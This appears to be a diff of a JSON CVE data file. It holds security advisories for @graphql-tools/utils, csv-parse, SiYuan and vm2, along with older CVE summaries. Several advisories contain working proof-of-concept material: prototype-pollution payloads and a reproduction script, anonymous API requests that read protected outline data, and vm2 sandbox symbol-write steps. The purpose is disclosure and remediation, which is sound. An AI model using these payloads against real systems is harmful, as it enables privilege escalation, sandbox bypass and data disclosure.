the gateway or client process.\n\nComparable paths through the same helper, for contrast:\n\n- Plain string segment `\"__proto__\"` -> blocked by strict equality, lines 50-52 (confirmed by a control case in testing)\n- Array segment `[\"__proto__\"]` -> **unsafe: passes the guard at lines 50-52, then coerced to the `__proto__` key at lines 53-57**\n- Same operation in 10.10.0 and earlier, which used `dset` -> not exploitable (0/5 attack payloads succeeded)\n\n## Impact\n\nA malicious incremental GraphQL response can add arbitrary properties with attacker-chosen values to `Object.prototype` in the consuming Node.js process. Because every plain object inherits from it, this can change authorization and configuration checks and the behavior of unrelated code elsewhere in the process — a networked PoC set `Object.prototype.isAdmin = true` and `Object.prototype.ownerEmail`, after which a consumer-style check `opts.isAdmin === true` on a freshly created `{}` returned `true`.\n\nThe delta over the safe behaviour: without this traversal flaw, a hostile upstream response can only influence the GraphQL data returned to the caller — a bounded, in-band effect. With `path: [[\"__proto__\"], \"isAdmin\"]`, the write lands on `Object.prototype`, escaping the response object entirely and affecting objects created later and code that never touches the response.\n\nScoring note: **this report deliberately carries no CVSS vector.** No score was produced for it, and exploitability depends on the consuming application's data flow — specifically whether it merges incremental results from an upstream it does not control, and how much it relies on inherited defaults. Consumers who are **not** affected: anything on `@graphql-tools/utils` 10.10.0 or earlier (the `dset`-based implementation blocked all tested payloads); processes that freeze `Object.prototype`; and consumers that runtime-validate incremental `path` segments to primitives before calling the helper. Note also that `graphql-tools`' own production code does not call `mergeIncrementalResult` directly — it is exported for consumers assembling incremental transport results.\n\n## Preconditions\n\n1. The consumer calls the public `mergeIncrementalResult` helper on incremental payloads received from another GraphQL server or other untrusted transport. No special options are needed.\n2. The incremental payload is not runtime-validated to contain only primitive string/number `path` segments before the call. This is the default: `packages/utils/src/index.ts:55` exports the helper directly, with no runtime validation and no documented warning, and the behaviour is not documented as a caller responsibility.\n3. The attacker can return a malformed incremental `path` value — i.e. controls, has compromised, or can MITM the upstream subgraph/transport.\n4. The process has not frozen `Object.prototype`.\n\nThis requires **no** non-standard usage, monkey-patching, or unusual configuration: the documented happy path of the exported helper is affected. The only defense present in the code is the strict-equality forbidden-key check added at lines 50 and 60, which itself shows the author treats these path segments as untrusted input. No documentation warning about the trust requirement was found (documentation review is limited to the exported symbol at `packages/utils/src/index.ts:55`; a broader docs audit is **not verified**).\n\n## Data flow\n\n1. **Source** — the attacker-controlled `incrementalResult.path`, taken from the object passed to the public merge helper, is spread into the key path: `const path = ['data', ...(incrementalResult.path ?? [])];` ([`packages/utils/src/mergeIncrementalResult.ts:12`](https://github.com/ardatan/graphql-tools/blob/134d67ae36a559651f43ec7fe4a9da76f4a00c2b/packages/utils/src/mergeIncrementalResult.ts#L12)).\n2. **Propagation** — `setObjectKeyPath` compares the unvalidated segment against the forbidden strings with `===` only; a non-primitive segment is never equal to any of them, so it passes unchanged ([`packages/utils/src/mergeIncrementalResult.ts:48-52`](https://github.com/ardatan/graphql-tools/blob/134d67ae36a559651f43ec7fe4a9da76f4a00c2b/packages/utils/src/mergeIncrementalResult.ts#L48-L52)).\n3. **Sink** — `current[key]` performs `ToPropertyKey` coercion, turning the array segment `[\"__proto__\"]` into the key `\"__proto__\"` and resolving `Object.prototype`; the following segment is then assigned on that resolved object: `current[finalKey] = existingValue != null ? mergeDeep([existingValue, value]) : value` ([`packages/utils/src/mergeIncrementalResult.ts:53-57`](https://github.com/ardatan/graphql-tools/blob/134d67ae36a559651f43ec7fe4a9da76f4a00c2b/packages/utils/src/mergeIncrementalResult.ts#L53-L57), sink at [`:59-64`](https://github.com/ardatan/graphql-tools/blob/134d67ae36a559651f43ec7fe4a9da76f4a00c2b/packages/utils/src/mergeIncrementalResult.ts#L59-L64)).\n4. **Reachability** — the entry point is the public API `mergeIncrementalResult({ incrementalResult, executionResult })`, exported directly at [`packages/utils/src/index.ts:55`](https://github.com/ardatan/graphql-tools/blob/134d67ae36a559651f43ec7fe4a9da76f4a00c2b/packages/utils/src/index.ts#L55) for consumers that assemble incremental transport results. Testing confirmed the `data`, `items` (`@stream`) and recursive `incremental[]` branches are all affected.\n\n## Vulnerable code\n\n`packages/utils/src/mergeIncrementalResult.ts`, lines 12-64 at `134d67ae36a559651f43ec7fe4a9da76f4a00c2b` (extract; the `...` markers are elisions of intervening lines, not source text):\n\n```ts\nconst path = ['data', ...(incrementalResult.path ?? [])];\n...\nconst key = keyPath[i];\nif (key === '__proto__' || key === 'constructor' || key === 'prototype') return;\nif (current[key] == null) current[key] = ...;\ncurrent = current[key];\n...\ncurrent[finalKey] = existingValue != null ? mergeDeep([existingValue, value]) : value;\n```\n\n- The guard line (`key === '__proto__' || ...`, lines 50-52) is the intended defense; it is safe only for primitive string segments.\n- `current = current[key]` (lines 53-57) is where a non-primitive segment is coerced into a forbidden key — this is the traversal that escapes the response object.\n- `current[finalKey] = ...` (lines 59-64) is the sink: the write that lands on `Object.prototype`.\n- The final-segment check at lines 60-62 repeats the same strict-equality pattern and has the same weakness.\n\n## Reproduction\n\n**Verified — reproduced dynamically, not only by inspection.** Three independent reproductions were run:\n\n1. **Source level.** `packages/utils/src/{mergeIncrementalResult,mergeDeep,helpers}.ts` were copied from `master` unchanged except for retargeting relative `.js` import specifiers to `.ts`, then run under `node --experimental-strip-types --test`. 5/5 tests pass, including a control proving that the plain-string `\"__proto__\"` segment **is** blocked, while the payload `{\"path\":[[\"__proto__\"],\"polluted\"],\"data\":{\"pwned\":true}}` sets `Object.prototype.polluted = {pwned: true}` and leaves the `executionResult` as `{\"data\":{}}`. The `data`, `items` (`@stream`) and recursive `incremental[]` branches are all affected.\n2. **Published artifacts.** The same attacks were run against the real npm dist builds: 10.10.0 = 0/5 attacks succeed (still uses `dset`, which blocks it); 10.10.1, 11.0.0, 12.0.0 and 12.0.1 = 5/5 attacks succeed. This differential confirms the affected range and that `fbb58b51c4993ba9680ce6c2ef7203ab3a142713` introduced the issue; that commit is still the last one touching the file on `master`, so HEAD (`ccca0ff0dc8ea20726fd116b2f19a38709c30e62`) is unfixed.\n3. **Real call site over the network.** A local HTTP server returned a spec-shaped `multipart/mixed` `@defer` response whose deferred patches carry `path: [[\"__proto__\"],\"isAdmin\"]`. The client only `JSON.parse()`d the chunks and called the public `mergeIncrementalResult()`. Afterwards `Object.getOwnPropertyNames(Object.prototype)` contains `isAdmin` and `ownerEmail`, `({}).isAdmin === true`, and a consumer-style check `opts.isAdmin === true` on a fresh `{}` returns `true`.\n\nMinimal standalone reproduction:\n\n```ts\nimport { mergeIncrementalResult } from '@graphql-tools/utils';\n\nconst executionResult = { data: {} };\nconst incrementalResult = JSON.parse('{\"path\":[[\"__proto__\"],\"polluted\"],\"data\":\"yes\"}');\nmergeIncrementalResult({ incrementalResult, executionResult });\nconsole.log(({} as any).polluted); // expected vulnerable output: yes\ndelete (Object.prototype as any).polluted;\n```\n\nSteps: run the above under Node against the built `@graphql-tools/utils` package, then inspect a freshly created object after the merge.\n\n- **Expected:** the helper rejects the malformed path; `({} as any).polluted` remains `undefined` and no property is added to `Object.prototype`.\n- **Actual:** the write lands on `Object.prototype`; `({} as any).polluted` is `\"yes\"` on a fresh object, while `executionResult` is left as `{\"data\":{}}`.\n\n## Suggested remediation\n\nValidate the type of every path segment before it is used for property access, so that only primitive string/number keys ever reach bracket access — and compare against the forbidden names only after that validation.\n\n```ts\nfunction isSafeKey(key: unknown): key is string | number {\n  if (typeof key !== 'string' && typeof key !== 'number') return false;\n  return key !== '__proto__' && key !== 'constructor' && key !== 'prototype';\n}\n\n// walking segment\nconst key = keyPath[i];\nif (!isSafeKey(key)) return;\nif (!Object.prototype.hasOwnProperty.call(current, key) || current[key] == null) {\n  current[key] = ...;\n}\ncurrent = current[key];\n\n// final segment\nif (!isSafeKey(finalKey)) return;\ncurrent[finalKey] = existingValue != null ? mergeDeep([existingValue, value]) : value;\n```\n\nA stronger variant, if it fits the project's style: build intermediate containers with `Object.create(null)` and use own-property access (`Object.prototype.hasOwnProperty.call`) throughout the walk, so an inherited property can never be resolved or written even if a future guard is missed.\n\nNotes:\n\n- The final-segment check (lines 60-62) needs the same treatment as the walking check (lines 50-52); patching only one leaves the other reachable.\n- All three branches that reach this sink — `data`, `items` (`@stream`) and the recursive `incremental[]` handling — are affected by the same helper and are fixed together by validating in `setObjectKeyPath`.\n- Nothing outside this helper appears to need changing: 10.10.0 and earlier, which delegated to `dset`, were not exploitable by any of the tested payloads, so the regression is confined to the hand-rolled traversal added in `fbb58b51c4993ba9680ce6c2ef7203ab3a142713`.\n- Whether a released fix or backport policy is wanted for the 10.x and 11.x lines is the maintainers' call; no fix, advisory, or upstream issue currently exists for this.\n\nSuggested regression test alongside the existing tests for `mergeIncrementalResult` (exact spec file path: **unknown** — not identified in this review): assert that merging `{\"path\":[[\"__proto__\"],\"polluted\"],\"data\":\"yes\"}` leaves `({} as any).polluted` `undefined` and `Object.getOwnPropertyNames(Object.prototype)` unchanged, with a paired control asserting the plain-string `\"__proto__\"` segment is still rejected, and equivalents for an object-valued segment (e.g. `{\"toString\":() => \"__proto__\"}`-style coercion) and for the `items`/`incremental[]` branches.\n\n## Resolution\n\nFixed in `@graphql-tools/utils@12.0.2`, which is published on npm. `setObjectKeyPath` rejects a path unless every segment is a primitive string or number, and still blocks `__proto__`, `constructor`, and `prototype`. Upgrade to `>=12.0.2`.",
-      "cvssScore": 8.4,
+      "id": "CVE-2001-1528",
+      "summary": "AmTote International homebet program returns different error messages when invalid account numbers and PIN codes are provided, which allows remote attackers to determine the existence of valid account numbers via a brute force attack.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": "CWE-203",
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0235.html",
+        "http://www.iss.net/security_center/static/7185.php",
+        "http://www.securityfocus.com/bid/3371",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0235.html",
+        "http://www.iss.net/security_center/static/7185.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1529",
+      "summary": "Buffer overflow in rpc.yppasswdd (yppasswd server) in AIX allows attackers to gain unauthorized access via a long string.  NOTE: due to lack of details in the vendor advisory, it is not clear if this is the same issue as CVE-2001-0779.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "2026-10-22",
-      "modified": "2026-10-22",
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/aix/2001-q4/0009.html",
+        "http://archives.neohapsis.com/archives/aix/2001-q4/0009.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1076",
+      "summary": "Buffer overflow in the Web Messaging daemon for Ipswitch IMail before 7.12 allows remote attackers to execute arbitrary code via a long HTTP GET request for HTTP/1.0.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-10-04",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0326.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0363.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0368.html",
+        "http://support.ipswitch.com/kb/IM-20020729-DM01.htm",
+        "http://support.ipswitch.com/kb/IM-20020731-DM02.htm"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1234",
+      "summary": "violation.php3 in Phorum 3.0.7 allows remote attackers to send e-mails to arbitrary addresses and possibly use Phorum as a \"spam proxy\" by setting the Mod and ForumName parameters.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://cert.uni-stuttgart.de/archive/bugtraq/2000/01/msg00215.html",
+        "http://hispahack.ccc.de/mi020.html",
+        "http://www.digitalsec.net/stuff/z-mirrors/hispahack/mi020.htm",
+        "http://www.securityfocus.com/bid/2272",
+        "http://cert.uni-stuttgart.de/archive/bugtraq/2000/01/msg00215.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1185",
+      "summary": "The telnet proxy in RideWay PN proxy server allows remote attackers to cause a denial of service via a flood of connections that contain malformed requests.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-01-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0201.html",
+        "http://www.securityfocus.com/bid/1938",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0201.html",
+        "http://www.securityfocus.com/bid/1938"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1186",
+      "summary": "Buffer overflow in phf CGI program allows remote attackers to execute arbitrary commands by specifying a large number of arguments and including a long MIME header.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2001-01-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0221.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5970",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0221.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5970"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0939",
+      "summary": "eo420_GetStringFromVarPart in veo420.c for SAP database server (SAP DB) 7.4.03.27 and earlier may allow remote attackers to execute arbitrary code via a connect packet with a 256 byte segment to the niserver (aka serv.exe) process on TCP port 7269, which prevents the server from NULL terminating the string and leads to a buffer overflow.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-12-15",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.atstake.com/research/advisories/2003/a111703-1.txt",
+        "http://www.sapdb.org/7.4/new_relinfo.txt",
+        "http://www.atstake.com/research/advisories/2003/a111703-1.txt",
+        "http://www.sapdb.org/7.4/new_relinfo.txt"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-85063",
+      "summary": "### Impact\nWith columns: true and group_columns_by_name: true, a duplicated __proto__  header causes the duplicate-column branch to assign an array to obj['__proto__'], invoking the __proto__ setter and replacing the parsed record object's prototype with attacker-controlled data. Fixed in 7.0.2 (Object.hasOwn duplicate check + Object.defineProperty assignment).\n\n### Patches\nThe problem been patched.\n\n### Workarounds\nDisable usage of both the columns and  group_columns_by_name options.\n\n### References\nissue #496, PR #497",
+      "cvssScore": 6.9,
+      "severity": "Medium",
+      "published": "2026-09-08",
+      "modified": "2026-09-08",
       "cwe": {
         "cwe_id": "CWE-1321",
         "name": "Improperly Controlled Modification of Object Prototype Attributes ('Prototype Pollution')"
       },
       "references": [
-        "https://github.com/ardatan/graphql-tools/security/advisories/GHSA-c4qx-w738-7hr3",
-        "https://github.com/ardatan/graphql-tools/pull/8467",
-        "https://github.com/ardatan/graphql-tools/commit/19f5b3373fd7ace0688d19950fc529ce8347952a",
-        "https://github.com/ardatan/graphql-tools/commit/20d36a5c6eb8fd5524420988e01a48618c450d70",
-        "https://github.com/ardatan/graphql-tools/releases/tag/@graphql-tools/utils@12.0.2"
+        "https://github.com/adaltas/node-csv/security/advisories/GHSA-8cw4-87c7-c6xx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85063",
+        "https://github.com/adaltas/node-csv/issues/496",
+        "https://github.com/adaltas/node-csv/pull/497",
+        "https://github.com/adaltas/node-csv/commit/eb4d1484589c976dcb977db8dd0b90e015a6f66e"
       ],
       "vulnerableProducts": [
-        "@graphql-tools/utils npm"
+        "csv-parse npm"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-1221",
-      "summary": "BEA WebLogic Express and Server 7.0 through 8.1 SP 1, under certain circumstances when a request to use T3 over SSL (t3s) is made to the insecure T3 port, may use a non-SSL connection for the communication, which could allow attackers to sniff sessions.",
-      "cvssScore": 5,
+      "id": "CVE-1999-0181",
+      "summary": "The wall daemon can be used for denial of service, social engineering attacks, or to execute remote commands.",
+      "cvssScore": 6.8,
       "severity": "Medium",
-      "published": "2003-12-31",
+      "published": "1994-01-01",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://dev2dev.bea.com/pub/advisory/32",
-        "http://www.securityfocus.com/bid/9034",
-        "http://dev2dev.bea.com/pub/advisory/32",
-        "http://www.securityfocus.com/bid/9034"
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0181",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0181"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "unknown"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-1222",
-      "summary": "BEA Weblogic Express and Server 8.0 through 8.1 SP 1, when using a foreign Java Message Service (JMS) provider, echoes the password for the foreign provider to the console and stores it in cleartext in config.xml, which could allow attackers to obtain the password.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://dev2dev.bea.com/pub/advisory/63",
-        "http://www.securityfocus.com/bid/9034",
-        "http://dev2dev.bea.com/pub/advisory/63",
-        "http://www.securityfocus.com/bid/9034"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0465",
-      "summary": "Internet Explorer 4.x and 5.x does not properly verify the domain of a  frame within a browser window, which allows a remote attacker to read client files via the frame, aka the \"Frame Domain Verification\" vulnerability.",
-      "cvssScore": 5.1,
-      "severity": "Medium",
-      "published": "2000-05-17",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.microsoft.com/technet/support/kb.asp?ID=251108",
-        "http://www.microsoft.com/technet/support/kb.asp?ID=255676",
-        "http://www.securityfocus.com/bid/1224",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-033",
-        "http://www.microsoft.com/technet/support/kb.asp?ID=251108"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1425",
-      "summary": "guestbook.cgi in cPanel 5.0 allows remote attackers to execute arbitrary commands via the template parameter.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2003-12-31",
-      "modified": null,
-      "cwe": "CWE-20",
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0087.html",
-        "http://www.securityfocus.com/bid/6882",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11356",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0087.html",
-        "http://www.securityfocus.com/bid/6882"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1785",
-      "summary": "SQL injection vulnerability in calendar.php for Invision Power Board 1.3 allows remote attackers to execute arbitrary SQL commands via the m parameter, which sets the $this->chosen_month variable.",
+      "id": "CVE-2002-0823",
+      "summary": "Buffer overflow in Winhlp32.exe allows remote attackers to execute arbitrary code via an HTML document that calls the HTML Help ActiveX control (HHCtrl.ocx) with a long pathname in the Item parameter.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2004-01-03",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://forums.invisionpower.com/index.php?act=ST&f=1&t=108786",
-        "http://secunia.com/advisories/10530",
-        "http://www.osvdb.org/3319",
-        "http://www.securityfocus.com/archive/1/348821",
-        "http://www.securityfocus.com/bid/9353"
+        "http://marc.info/?l=bugtraq&m=102822806329440&w=2",
+        "http://support.microsoft.com/default.aspx?scid=kb%3Ben-us%3Bq293338",
+        "http://www.iss.net/security_center/static/9746.php",
+        "http://www.osvdb.org/2991",
+        "http://www.securityfocus.com/bid/4857"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-1786",
-      "summary": "PortalApp places user credentials under the web root with insufficient access control, which allows remote attackers to gain access to sensitive information via a direct request to 8275.mdb.",
+      "id": "CVE-2002-2380",
+      "summary": "NetDSL ADSL Modem 800 with Microsoft Network firmware 5.5.11 allows remote attackers to gain access to configuration menus by sniffing undocumented usernames and passwords from network traffic.",
+      "cvssScore": 6.4,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": "CWE-200",
+      "references": [
+        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/10/msg00416.html",
+        "http://www.iss.net/security_center/static/10498.php",
+        "http://www.securityfocus.com/bid/6064",
+        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/10/msg00416.html",
+        "http://www.iss.net/security_center/static/10498.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-73607",
+      "summary": "### Summary\n\n`/api/storage/getOutlineStorage` is registered with `CheckAuth` only and performs no authorization of any kind. Given a document identifier it returns that document's stored outline state, regardless of the document's publish tier.\n\nThe two write endpoints for the same data, `setOutlineStorage` and `removeOutlineStorage`, both carry `CheckAdminRole` and `CheckReadonly`. Only the read path is unguarded.\n\n### Details\n\n**Routes.** `kernel/api/router.go:103` on master, `:108` on the development branch:\n\n```go\nginServer.Handle(\"POST\", \"/api/storage/getOutlineStorage\",    model.CheckAuth, getOutlineStorage)\nginServer.Handle(\"POST\", \"/api/storage/setOutlineStorage\",    model.CheckAuth, model.CheckAdminRole, model.CheckReadonly, setOutlineStorage)\nginServer.Handle(\"POST\", \"/api/storage/removeOutlineStorage\", model.CheckAuth, model.CheckAdminRole, model.CheckReadonly, removeOutlineStorage)\n```\n\n**Handler.** `kernel/api/storage.go:466` on the development branch, `:469` on master, identical. It binds `docID` and calls `model.GetOutlineStorage(docID)`, which iterates the stored outline documents and returns the entry whose `DocID` matches. There is no filter function on this path at all: no `*gin.Context`, no publish-access check, no password check, no visibility check. The caller supplies the identifier and receives the payload.\n\n**What is stored.** `type OutlineDoc { DocID string; Data map[string]any }`. The client writes it from `app/src/layout/dock/Outline.ts:742`:\n\n```js\nfetchPost(\"/api/storage/setOutlineStorage\", {\n    docID: this.blockId,\n    val: { expandIds: this.tree.getExpandIds() }\n});\n```\n\nSo the payload is the set of heading block identifiers the administrator has expanded in the outline pane for that document. Secondarily, an empty result versus a populated one indicates whether the administrator has ever worked with that document's outline.\n\n**Not covered by the local-storage fix.** Commit `4daee87d4` addressed `getLocalStorage`, `getLocalStorageVal`, `getLocalStorageVals` and `FilterLocalStorageByPublishAccess`. The word \"outline\" does not appear in that diff. That filter was under-inclusive; this endpoint has no filter to be under-inclusive.\n\n### Proof of Concept\n\nKernel 3.7.2, publish mode on port 6808, `Publish.Auth.Enable` false, anonymous client with no auth header.\n\nAn administrator wrote outline state through the authenticated port:\n\n```\nPOST /api/storage/setOutlineStorage\n{\"docID\":\"<doc id>\",\"val\":{\"openIDs\":[\"<heading id>\",\"<heading id>\"]}}\n→ {\"code\":0,\"msg\":\"\",\"data\":null}\n```\n\nThe same value read back anonymously:\n\n```\nPOST http://127.0.0.1:6808/api/storage/getOutlineStorage\n{\"docID\":\"<doc id>\"}\n→ {\"code\":0,\"msg\":\"\",\"data\":{\"openIDs\":[\"<heading id>\",\"<heading id>\"]}}\n```\n\nWith that document set to the forbidden tier, on the same anonymous session:\n\n| Endpoint | Result |\n|---|---|\n| `getDoc` (control) | `protyle-password--forbidden` placeholder, content withheld |\n| `getOutlineStorage` | full payload returned |\n\nThe control establishes that the session is correctly denied the document itself.\n\n### Impact\n\nAn anonymous reader in publish mode, or any publish `RoleReader`, retrieves the administrator's outline state for any document whose identifier they hold, including documents in the forbidden tier that the publish filters otherwise withhold entirely. The disclosed values are heading block identifiers, usable as input to other endpoints, and the presence or absence of an entry indicates whether the administrator has worked with that document.\n\nNo document text is returned. Confidentiality only.\n\n### Suggested fix\n\nGate the read path as the write paths already are. Either add `CheckAdminRole` and `CheckReadonly` at the route, matching `setOutlineStorage` and `removeOutlineStorage`, or pass `*gin.Context` into `GetOutlineStorage` and apply `checkBlockTreeAccessableByPublishAccess` against the requested `docID` before returning anything.",
+      "cvssScore": 5.8,
+      "severity": "Medium",
+      "published": "2026-10-01",
+      "modified": "2026-10-01",
+      "cwe": {
+        "cwe_id": "CWE-862",
+        "name": "Missing Authorization"
+      },
+      "references": [
+        "https://github.com/siyuan-note/siyuan/security/advisories/GHSA-53fp-9jmv-227g",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-73607",
+        "https://github.com/siyuan-note/siyuan/releases/tag/v3.8.0",
+        "https://www.vulncheck.com/advisories/siyuan-before-information-disclosure-via-getoutlinestorage",
+        "https://github.com/advisories/GHSA-53fp-9jmv-227g"
+      ],
+      "vulnerableProducts": [
+        "github.com/siyuan-note/siyuan/kernel go"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-92952",
+      "summary": "## Summary\n\nvm2 current head (`v3.11.5`, commit `7a1f5100b96f48d34e0fe104ab37c0acc5944f92`) still exposes registered Node.js internal symbols from host WebStream prototypes to sandbox code.\n\nThe prior `nodejs.*` symbol hardening blocks `Symbol.for('nodejs.<name>')` at the source, but the extraction filters and bridge write traps still enumerate a fixed set of known registered symbols. On Node.js `v25.8.0`, `stream/web` exposes two additional registered symbols:\n\n- `nodejs.stream.disturbed`\n- `nodejs.stream.errored`\n\nSandbox code can extract those real host symbols with `Object.getOwnPropertySymbols(streamWeb.ReadableStream.prototype)` and then use them as write keys on host objects. On a real host `ReadableStream`, an attacker can make `stream.Readable.isDisturbed(stream)` return `false` after the stream has already been read.\n\n## Technical Details\n\n`lib/setup-sandbox.js` correctly blocks future `nodejs.*` keys at the `Symbol.for()` source:\n\n```js\nif (apply(localStringStartsWith, keyStr, ['nodejs.'])) {\n  ...\n  return fresh;\n}\n```\n\nHowever, the extraction filters are still driven by a fixed `realDangerousSymbols` list. That list does not include `nodejs.stream.disturbed` or `nodejs.stream.errored`, so `Object.getOwnPropertySymbols()` and related paths can still return those real host symbols.\n\n`lib/bridge.js` has the same fixed-list problem in `isDangerousCrossRealmSymbol()` and in the host-result scrub list. Because the two new symbols are not recognized, the `set` and `defineProperty` traps allow sandbox-originated writes using those keys.\n\nCurrent-head source references:\n\n- `lib/setup-sandbox.js:180-196` denies `Symbol.for('nodejs.*')` by namespace.\n- `lib/setup-sandbox.js:214-230` uses a fixed `realDangerousSymbols` list for extraction filtering; the two reported symbols are absent.\n- `lib/bridge.js:187-199` uses a fixed `isDangerousCrossRealmSymbol()` list; the two reported symbols are absent.\n- `lib/bridge.js:1499-1509` treats the write trap as the last line of defense, but it only rejects keys recognized by that fixed list.\n\n## Impact\n\nSandbox code can corrupt host-visible WebStream state checks for host WebStream objects that cross into the sandbox. In the validated PoV, a stream that the host has already consumed is made to appear undisturbed to `stream.Readable.isDisturbed()`.\n\nThis can bypass host logic that relies on Node's public stream-state helpers to enforce one-shot body consumption, reject errored streams, or decide whether a host WebStream is safe to hand to another component.\n\nThis is not a host-code-execution primitive in the current PoV. The report is an incomplete-fix / guard-coverage gap in the same symbol-boundary family as the prior `nodejs.*` symbol advisory.\n\n## Affected Package/Versions\n\nConfirmed affected on Node.js `v25.8.0`:\n\n- `v3.11.4`\n- `v3.11.5`\n- current head `7a1f5100b96f48d34e0fe104ab37c0acc5944f92`\n\n`v3.11.3` is also affected, but it predates the broader `nodejs.*` symbol fix. For this incomplete-fix report, the suggested affected range is `>= 3.11.4, <= 3.11.5` on Node.js versions where these stream symbols exist.\n\nNo patched version is known.\n\n## Configuration Required\n\nThe PoV uses a `VM` where the embedder exposes a host WebStream object and the host `stream/web` module object to sandbox code:\n\n```js\nconst vm = new VM({ sandbox: { rs, streamWeb } });\n```\n\nThis matches the same trust boundary as the earlier cross-realm symbol-write class: sandbox code must not be able to obtain registered Node.js internal symbols and write them back onto host objects.\n\nThe PoV is local-only. It does not require network access, a public target, `NodeVM` builtin access, `process`, filesystem access, or child-process access.\n\n## Local Proof of Concept\n\nRun from the `oss-zero-day-harness` directory:\n\n```sh\nnode submission-bundle/vm2-pov-test-incomplete-nodejs-stream-symbol-filter/pov-nodejs-stream-symbol-incomplete-fix.js\n```\n\nThe PoV:\n\n1. The host creates a `ReadableStream`.\n2. The host reads one chunk so `stream.Readable.isDisturbed(rs)` is `true`.\n3. Sandbox code confirms `Symbol.for('nodejs.stream.disturbed')` is blocked and returns a sandbox-local symbol.\n4. Sandbox code extracts the real registered `nodejs.stream.disturbed` / `nodejs.stream.errored` symbols from the host `ReadableStream.prototype`.\n5. Sandbox code writes an own `nodejs.stream.disturbed` property onto the host stream with value `false`.\n6. The host calls `stream.Readable.isDisturbed(rs)` again and receives `false`.\n\nObserved result on current head:\n\n```json\n{\n  \"beforeHostDisturbed\": true,\n  \"controls\": {\n    \"symbolForDisturbedIsRegistered\": false,\n    \"symbolForErroredIsRegistered\": false\n  },\n  \"extracted\": [\n    {\n      \"description\": \"nodejs.stream.disturbed\",\n      \"keyFor\": \"nodejs.stream.disturbed\"\n    },\n    {\n      \"description\": \"nodejs.stream.errored\",\n      \"keyFor\": \"nodejs.stream.errored\"\n    }\n  ],\n  \"overrideDisturbedOk\": true,\n  \"afterHostDisturbed\": false\n}\n```\n\n## Official Disclosure Policy Fit\n\nvm2's `SECURITY.md` asks reporters not to create a public issue and to submit It asks for reproduction steps, affected versions, environment/configuration details, and potential impact:\n\n- Policy: https://github.com/patriksimek/vm2/blob/main/SECURITY.md\n- Private report route: https://github.com/patriksimek/vm2/security/advisories/new\n\nThis bundle is formatted for that private GitHub report flow and should not be posted publicly before maintainer triage and a fixed release.\n\n## Suggested Fix Direction\n\nMake the dangerous-symbol checks namespace-based instead of list-based:\n\n- In `setup-sandbox.js`, make `isDangerousSymbol(sym)` return true for any registered symbol whose 